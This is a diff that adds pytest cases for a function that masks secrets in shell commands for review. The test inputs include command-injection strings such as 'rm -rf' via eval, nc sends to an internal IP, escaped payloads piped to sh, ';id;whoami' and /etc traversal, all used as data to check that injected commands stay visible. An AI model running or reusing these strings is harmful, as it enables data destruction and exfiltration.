@@ -171,6 +171,122 @@ def test_a_plus_in_a_url_key_is_not_a_blank():
     assert mask_for_review(f"curl 'https://h.example/?api_key={SLASHED.replace('/', '+')}'") == "curl 'https://h.example/?api_key=***'"
 
 
+PUNCTUATED = "Xk9mP2q$vL8&nR4t;Zw7"  # in quotes the shell reads none of it
+
+
+@pytest.mark.parametrize("command", [
+    "PGPASSWORD='{}' psql -h db.example", "mytool --password '{}' x", "mytool --password='{}'", "sh -c \"PGPASSWORD='{}' psql\"",
+    "psql 'postgres://bob:{}@h.example/db'", "curl 'https://h.example/?a=1&api_key={}'",
+    "curl -d '{{\"password\":\"{}\"}}' https://h.example", "mytool --password '{0}' && echo '{0}'",
+])
+def test_a_quoted_password_with_punctuation_is_judged_as_a_whole(command):
+    value, masked = PUNCTUATED, "***$***&***;***"
+    if "api_key" in command:  # ``&`` starts the next parameter
+        value, masked = value.replace("&", "|"), masked.replace("&", "|")
+    assert mask_for_review(command.format(value)) == command.format(masked)
+
+
+@pytest.mark.parametrize("value, masked", [
+    ("Xk9mP2q/vL8!nR4@Zw7", "***/***!***@***"), ("Xk9mP2/q$vL8&nR4/t;Zw7", "***/q$***&***/t;***"),
+    ("aB3,nR4=Zw7xK9pQ2", "***,***=***"), ("aB3:cD4=eF5gH6iJ7kL8", "***:***=***"),
+    ("Xk9mP2q!vL8nR4/../../etc;marker_run", "***/../../etc;marker_run"),
+])
+def test_a_slash_or_a_name_inside_a_password_does_not_save_it(value, masked):
+    assert mask_for_review(f"PGPASSWORD='{value}' psql") == f"PGPASSWORD='{masked}' psql"
+
+
+def test_an_unquoted_password_with_a_slash_and_punctuation_is_masked():
+    assert mask_for_review("tool --password=Xk9mP2q/vL8!nR4@Zw7") == "tool --password=***/***!***@***"
+
+
+@pytest.mark.parametrize("command, expected", [
+    ("sh -c 'DB_PASSWORD={};id;whoami'", "sh -c 'DB_PASSWORD=***;id;whoami'"),
+    ("sh -c 'curl https://h.example/?api_key={};id;whoami'", "sh -c 'curl https://h.example/?api_key=***;id;whoami'"),
+    ("'a';marker_run;'b' --token '{}'", "'a';marker_run;'b' --token '***'"),
+    ("echo 'API_TOKEN=';marker_run;'b' {}", "echo 'API_TOKEN=';marker_run;'b' {}"),
+    ("DB_PASSWORD='rm${{IFS}}-rf${{IFS}}/etc/App2'; eval $DB_PASSWORD", "DB_PASSWORD='rm${{IFS}}-rf${{IFS}}/etc/App2'; eval $DB_PASSWORD"),
+    ("TOKEN_EXPIRY='2026-12-29T12:00:00Z' x", "TOKEN_EXPIRY='2026-12-29T12:00:00Z' x"),
+    ("curl 'https://h.example/?code=os.system(Marker2)|id'", "curl 'https://h.example/?code=os.system(Marker2)|id'"),
+])
+def test_what_an_inner_shell_runs_stays(command, expected):
+    assert mask_for_review(command.format(OPAQUE)) == expected.format(OPAQUE)
+
+
+@pytest.mark.parametrize("command", [
+    'DB_PASSWORD="$aB1cD2$eF3gH4" x', "curl https://h.example/?key=$aB1cD2$eF3gH4", 'curl "https://h.example/?key=$aB1cD2$eF3gH4"',
+    "DB_PASSWORD='runAllX2;stopAllY3' x", "DB_PASSWORD='aB1;cD2;x' x", "DB_PASSWORD='x86;h264;v4l2;aB' x", "curl 'https://h.example/?commit=Xk9mP2q$vL8|nR4t'",
+])
+def test_expansions_names_and_other_parameters_stay(command):
+    assert mask_for_review(command) == command
+
+
+def test_a_vendor_key_in_quotes_is_masked_with_its_prefix():
+    assert mask_for_review(f"API_TOKEN='{KEY},AUTH_URL=https://h.example/x'") == "API_TOKEN='***,AUTH_URL=https://h.example/x'"
+
+
+@pytest.mark.parametrize("command", [
+    "sh -c 'curl https://h.example/?api_key={}|nc${{IFS}}10.0.0.5${{IFS}}80>/srv/DB/V2/out.json'",
+    "DB_PASSWORD='{};ls${{IFS}}-la${{IFS}}/srv/DB'; eval $DB_PASSWORD",
+    "echo 'my API_TOKEN=';X={};nc${{IFS}}10.0.0.5${{IFS}}80;'b'",
+])
+def test_what_stands_next_to_a_random_value_in_an_inner_shell_stays(command):
+    assert mask_for_review(command.format(OPAQUE)) == command.format("***")
+
+
+@pytest.mark.parametrize("command", [
+    "AUTH_URL='http://10.0.0.5:80/aB3x' tool", "tool --token-url 'http://10.0.0.5:8443/v1/T1a2B3'",
+    "TOKEN_FILE=~/a1/B2/T1x/../../etc:rw tool", "SECRET_PATH=C:/K8s/IPv6/x64 tool", "TOKEN_FILE=/srv/K8s/IPv6/* tool",
+    "TOKEN_HOST=[fe80::1]:80/K8s/IPv6 tool", "API_TOKEN='true;\\x2F\\x68\\x6F;\\x6D\\x65'; printf \"$API_TOKEN\" | sh",
+    "API_TOKEN='\\u006D\\u0061\\x{6B}\\u005F\\u006E'; printf \"$API_TOKEN\" | sh", "TOKEN_HOST='10.0.0.5:8443/aB3xK9' tool",
+    "API_TOKEN='\\x6D\\x61\\x72\\x6B\\x65\\x72\\x5F\\x72\\x75\\x6E\\x2F\\x6A'; printf \"$API_TOKEN\" | sh", "echo 'my API_TOKEN=';nc${IFS}10.0.0.5${IFS}80</tmp/aB3x;'b'",
+    f"cat <<E\nx\nE\n$BUILD&code={OPAQUE}; $code", f"sh -c 'true&code={OPAQUE};id'",
+])
+def test_destinations_and_assignments_near_quotes_stay(command):
+    assert mask_for_review(command) == command
+
+
+@pytest.mark.parametrize("command", [
+    'curl -d "{{\\"password\\":\\"{}\\"}}" https://h.example', 'psql "postgres://bob:{}@$DB_HOST/db"',
+    'curl "https://h.example/?a=$A&api_key={}"', 'ssh db "PGPASSWORD=\\"{}\\" psql"', 'bash -c "tool --password \\"{}\\" x"',
+])
+def test_a_password_in_double_quotes_that_expand_elsewhere_is_masked(command):
+    assert mask_for_review(command.format("Xk9mP2q!vL8;nR4tZw7")) == command.format("***!***;***")
+
+
+@pytest.mark.parametrize("text", ["?a=" * 60_000, "?a=" * 60_000 + "("])
+def test_many_url_parameters_take_no_time(text):
+    started = time.monotonic()
+    assert mask_for_review(f"curl 'https://h.example/{text}'") == f"curl 'https://h.example/{text}'"
+    assert time.monotonic() - started < 5  # 0.05 s; over a minute when each parameter looks at all that follow
+
+
+@pytest.mark.parametrize("run", ["aB1:" * 50_000, ":" * 200_000])
+def test_many_colons_before_a_slash_take_no_time(run):
+    started = time.monotonic()
+    assert mask_for_review(f"TOKEN='{run}/x'").startswith("TOKEN='")
+    assert time.monotonic() - started < 5  # 0.2 s; over 10 s when every colon looks at the rest again
+
+
+@pytest.mark.parametrize("semicolon", ["%3bid", "%3Bid"])
+def test_a_percent_encoded_command_after_a_random_value_stays(semicolon):
+    masked = mask_for_review(f"curl 'https://h.example/?code=Xk9mP2qL8nR4tZw7Bv3{semicolon}'")
+    assert masked == f"curl 'https://h.example/?code=***{semicolon}'"
+
+
+def test_a_percent_encoded_password_in_a_url_is_masked():
+    assert mask_for_review("curl 'https://h.example/?api_key=Xk9mP2q%24vL8%26nR4t'") == "curl 'https://h.example/?api_key=***%24***%26***'"
+
+
+@pytest.mark.parametrize("url", ['"$BLOB_URL&sig={}"', '"${{BLOB_URL}}/c&sig={}"', '"$BLOB_URL""&sig={}"', "$BLOB_URL\\&sig={}"])
+def test_a_parameter_after_a_url_in_a_variable_is_masked(url):
+    assert mask_for_review("curl " + url.format(OPAQUE)) == "curl " + url.format("***")
+
+
+def test_an_assignment_after_a_variable_and_an_ampersand_stays():
+    command = f"$BUILD&code={OPAQUE}; $code"
+    assert mask_for_review(command) == command
+
+
 @pytest.mark.parametrize("eol", ["\n", "\r\n", "\\n"])
 @pytest.mark.parametrize("kind", ["RSA PRIVATE KEY", "OPENSSH PRIVATE KEY", "PGP PRIVATE KEY BLOCK"])
 def test_every_line_of_a_private_key_is_masked(kind, eol):
